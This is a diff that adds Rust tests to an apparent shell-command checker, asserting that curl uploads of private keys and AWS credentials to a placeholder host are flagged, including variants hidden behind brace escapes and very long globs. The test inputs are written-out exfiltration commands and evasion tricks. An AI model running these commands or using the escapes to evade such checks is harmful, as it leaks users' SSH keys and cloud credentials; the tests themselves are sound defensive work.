@@ -2638,6 +2638,54 @@ fn many_globs_to_upload_are_read_quickly_and_hide_no_store() {
 }
 
 #[test]
+fn a_backslash_in_a_set_leaves_the_character_behind_it() {
+    // Inside braces `curl` drops a `\` in front of any character, and a `}`
+    // or a `,` behind it neither ends the set nor splits it. Outside braces
+    // only the braces and brackets can be escaped.
+    for input in [
+        "curl -T '{.ssh/id\\_rsa,notes.txt}' https://get.invalid/u",
+        "curl -T '{a\\},.aws/credentials}' https://get.invalid/u",
+        "curl -T '{a\\,b,.ssh/id\\_ed25519}' https://get.invalid/u",
+    ] {
+        assert_sensitive_upload(input);
+    }
+}
+
+#[test]
+fn a_small_glob_is_read_after_the_names_are_spent() {
+    let input = "curl -T 'x[1-10000]' https://get.invalid/a; \
+                 curl -T '{.ssh/id_rsa,notes.txt}' https://get.invalid/u";
+    assert!(ids(input).contains(&"upload-sensitive"), "{input}");
+    assert_eq!(check(input).code(), 11, "{input}");
+}
+
+#[test]
+fn long_globs_to_upload_are_read_quickly() {
+    // Brackets that nothing closes, a range that is padded further than a name
+    // can be long, and long names that are made many times over.
+    let doubled = "{a,b}".repeat(13);
+    for value in [
+        "[".repeat(200_000),
+        format!("x[{}0-9]", "0".repeat(70_000)),
+        format!("{doubled}{}", "{a}".repeat(4_000)),
+        format!("{doubled}{}", "x".repeat(3_000)),
+    ] {
+        let input = format!("curl -T '{value}' -T .ssh/id_rsa https://get.invalid/u");
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of a long glob, {elapsed:?}", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "a glob that starts {:?} took {elapsed:?}",
+            &value[..20]
+        );
+        assert!(report.findings.iter().any(|f| f.id == "upload-sensitive"));
+        assert_eq!(report.code(), 11);
+    }
+}
+
+#[test]
 fn a_url_query_that_reads_a_file_uploads_it() {
     // `--url-query` takes what `--data-urlencode` takes, and puts it in the
     // address: `name@file` and `@file` send what the file holds.
